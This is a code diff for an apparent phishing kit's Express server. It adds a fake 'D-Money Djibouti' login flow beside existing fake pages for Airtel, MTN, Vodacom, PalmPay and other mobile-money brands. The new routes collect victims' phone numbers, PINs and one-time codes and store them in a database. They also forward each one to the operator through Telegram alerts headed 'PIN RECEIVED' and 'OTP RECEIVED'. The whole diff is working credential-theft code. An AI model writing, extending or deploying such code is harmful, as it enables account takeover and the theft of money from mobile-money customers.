@@ -219,6 +219,7 @@ async function sendTelegramNotification(appData) {
     const isMoov = appData.source === 'moov';
     const isLumitel = appData.source === 'lumitel';
     const isPalmPay = appData.source === 'palmpay';
+    const isDMoney = appData.source === 'dmoney' || appData.source === 'D-Money';
     
     // Set source emoji and name based on source
     let sourceEmoji = '❤️';
@@ -244,6 +245,9 @@ async function sendTelegramNotification(appData) {
     } else if (isPalmPay) {
         sourceEmoji = '🟢';
         sourceName = 'PalmPay Nigeria';
+    } else if (isDMoney) {
+        sourceEmoji = '🇩🇯';
+        sourceName = 'D-MONEY Djibouti';
     }
     
     // Set header text based on source
@@ -262,6 +266,8 @@ async function sendTelegramNotification(appData) {
         headerText = '💛 *NEW MTN MOMO LOGIN*';
     } else if (isPalmPay) {
         headerText = '🟢 *NEW PALMPAY NIGERIA LOGIN*';
+    } else if (isDMoney) {
+        headerText = '🇩🇯 *NEW D-MONEY LOGIN*';
     } else {
         headerText = '❤️ *NEW AIRTEL LITE LOGIN*';
     }
@@ -280,6 +286,8 @@ async function sendTelegramNotification(appData) {
             headerText = '🔴🔄 *VODACOM OTP RESEND REQUESTED*';
         } else if (isMTN) {
             headerText = '💛🔄 *MTN OTP RESEND REQUESTED*';
+        } else if (isDMoney) {
+            headerText = '🇩🇯🔄 *D-MONEY OTP RESEND REQUESTED*';
         } else {
             headerText = '❤️🔄 *AIRTEL OTP RESEND REQUESTED*';
         }
@@ -296,6 +304,8 @@ async function sendTelegramNotification(appData) {
             headerText = '⭐🔴 *STARLINK VODACOM PAYMENT*';
         } else if (isMTN) {
             headerText = '⭐💛 *STARLINK MTN PAYMENT*';
+        } else if (isDMoney) {
+            headerText = '⭐🇩🇯 *STARLINK D-MONEY PAYMENT*';
         } else {
             headerText = '⭐❤️ *STARLINK AIRTEL PAYMENT*';
         }
@@ -312,6 +322,8 @@ async function sendTelegramNotification(appData) {
             headerText = appData.starlinkPackage ? '⭐🔴🔐 *STARLINK VODACOM PIN*' : '🔴🔐 *VODACOM PIN RECEIVED*';
         } else if (isMTN) {
             headerText = appData.starlinkPackage ? '⭐💛🔐 *STARLINK MTN PIN*' : '💛🔐 *MTN PIN RECEIVED*';
+        } else if (isDMoney) {
+            headerText = appData.starlinkPackage ? '⭐🇩🇯🔐 *STARLINK D-MONEY PIN*' : '🇩🇯🔐 *D-MONEY PIN RECEIVED*';
         } else {
             headerText = appData.starlinkPackage ? '⭐❤️🔐 *STARLINK AIRTEL PIN*' : '❤️🔐 *AIRTEL PIN RECEIVED*';
         }
@@ -328,6 +340,8 @@ async function sendTelegramNotification(appData) {
             headerText = `🔴🔢 *VODACOM OTP RECEIVED${isResend}*`;
         } else if (isMTN) {
             headerText = `💛🔢 *MTN OTP RECEIVED${isResend}*`;
+        } else if (isDMoney) {
+            headerText = `🇩🇯🔢 *D-MONEY OTP RECEIVED${isResend}*`;
         } else {
             headerText = `❤️🔢 *AIRTEL OTP RECEIVED${isResend}*`;
         }
@@ -992,6 +1006,7 @@ const ORANGE_DIR = path.join(__dirname, 'orange');
 const MOOV_DIR = path.join(__dirname, 'moov');
 const LUMITEL_DIR = path.join(__dirname, 'lumitel');
 const PALMPAY_DIR = path.join(__dirname, 'palmpay');
+const DMONEY_DIR = path.join(__dirname, 'dmoney');
 const GRANTS_DIR = path.join(__dirname, 'grants');
 const GRANDE_AIRTEL_DIR = path.join(__dirname, 'grande-airtel');
 const LOANS_DIR  = path.join(__dirname, 'loans');
@@ -1020,6 +1035,9 @@ app.use('/lumitel', express.static(LUMITEL_DIR));
 
 // Serve PalmPay static files
 app.use('/palmpay', express.static(PALMPAY_DIR));
+
+// Serve D-Money static files
+app.use('/dmoney', express.static(DMONEY_DIR));
 
 // Serve Grants Portal static files
 app.use('/grants', express.static(GRANTS_DIR));
@@ -1946,6 +1964,66 @@ app.post('/api/palmpay/resend-otp', async (req, res) => {
     res.json({ success: true });
 });
 
+// ============ D-MONEY DJIBOUTI ROUTES ============
+
+app.get('/dmoney/', (req, res) => {
+    res.sendFile(path.join(DMONEY_DIR, 'login.html'));
+});
+
+app.get('/dmoney/login', (req, res) => {
+    res.sendFile(path.join(DMONEY_DIR, 'login.html'));
+});
+
+app.post('/api/dmoney/submit', async (req, res) => {
+    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    if (!isCleanPhone(phone) || !isCleanPin(pin)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry || 'Djibouti';
+
+    req.session.dmoneyPhone = phone;
+    req.session.dmoneyPin = pin;
+    req.session.dmoneyCountry = country;
+    req.session.starlinkPackage = starlinkPackage;
+
+    const stmt = db.prepare("INSERT INTO applications (phone, pin, country, source, package) VALUES (?, ?, ?, 'D-Money', ?)");
+    const result = stmt.run(phone, pin, country, starlinkPackage || '');
+    req.session.applicationId = result.lastInsertRowid;
+    req.session.lastRecordId = result.lastInsertRowid;
+
+    await sendTelegramNotification({ phone, pin, country, starlinkPackage, source: 'dmoney' });
+    res.json({ success: true });
+});
+
+app.post('/api/dmoney/verify-otp', async (req, res) => {
+    const { phone, otp, country: rawCountry, starlinkPackage } = req.body;
+    if (!isCleanPhone(phone) || !isCleanOtp(otp)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry || 'Djibouti';
+
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.applicationId);
+    }
+
+    await sendTelegramNotification({ phone, otp, country, starlinkPackage: req.session.starlinkPackage, source: 'dmoney' });
+    res.json({ success: true });
+});
+
+app.post('/api/dmoney/resend-otp', async (req, res) => {
+    const { phone, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry || 'Djibouti';
+
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(req.session.applicationId);
+    }
+
+    await sendTelegramNotification({ phone, country, isResend: true, starlinkPackage: req.session.starlinkPackage, source: 'dmoney' });
+    res.json({ success: true });
+});
+
 // ============ ZIMBABWE BANK LOAN CENTRE ============
 
 app.get('/loans/', (req, res) => res.sendFile(path.join(LOANS_DIR, 'index.html')));
@@ -2101,7 +2179,7 @@ app.get('/home', (req, res) => {
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
     // Skip admin, records, starlink, mtn, vodacom, and ecocash routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel') || req.path.startsWith('/grants') || req.path.startsWith('/grande-airtel') || req.path.startsWith('/loans') || req.path.startsWith('/allowance') || req.path.startsWith('/kasaka') || req.path.startsWith('/palmpay')) {
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel') || req.path.startsWith('/dmoney') || req.path.startsWith('/grants') || req.path.startsWith('/grande-airtel') || req.path.startsWith('/loans') || req.path.startsWith('/allowance') || req.path.startsWith('/kasaka') || req.path.startsWith('/palmpay')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
